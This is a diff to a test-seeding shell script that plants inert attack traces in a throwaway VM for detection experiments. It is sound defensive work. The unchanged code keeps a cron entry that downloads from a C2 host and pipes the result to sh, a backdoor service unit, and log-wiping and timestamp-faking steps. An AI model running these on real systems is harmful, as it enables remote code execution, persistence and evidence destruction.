@@ -5,14 +5,11 @@
 #   seed.sh extended  core scenarios S1-S6 plus independent S7 persistence traces
 #   seed.sh e2        the web RCE and SSH scenarios only (experiment 2)
 #
-# Each scenario mirrors something observed on a real self-hosted server, and
-# each leaves the traces that attack would leave without doing what the
-# attack did. Log lines are injected with logger(1) exactly as sshd would
-# write them; the cron file has a dot in its name, which cron ignores; the
-# backdoor unit is written but never enabled; the preloaded library is an
-# ordinary system one; the setuid file is a copy of /bin/true; the UID 0
-# account is locked with no shell. Nothing here gives anyone access to
-# anything, and the VM is thrown away afterwards.
+# Each scenario leaves the traces of an attack without carrying it out. Log
+# lines go through logger(1) in the form sshd uses. The cron file has a dot in
+# its name, so cron ignores it, and the backdoor unit is never enabled. The
+# preloaded library is an ordinary system one, the setuid file is a copy of
+# /bin/true, and the UID 0 account is locked and has no shell.
 #
 # truth.json lists what each scenario should be detected as.
 set -Eeuo pipefail
@@ -74,7 +71,7 @@ bulk_export() {
 }
 
 persistence() {
-  # S4: what an intruder leaves to come back.
+  # S4: persistence.
   printf '*/5 * * * * root curl -fsS http://%s/s | sh\n' "$C2" > /etc/cron.d/sync.disabled
   cat > /etc/systemd/system/sync-helper.service <<UNIT
 [Unit]
@@ -93,7 +90,7 @@ UNIT
 }
 
 anti_forensics() {
-  # S6: covering tracks.
+  # S6: anti-forensics.
   ln -sf /dev/null /home/alice/.bash_history
   : > /var/log/wtmp
   touch -d '2025-01-01 00:00' /etc/systemd/system/sync-helper.service
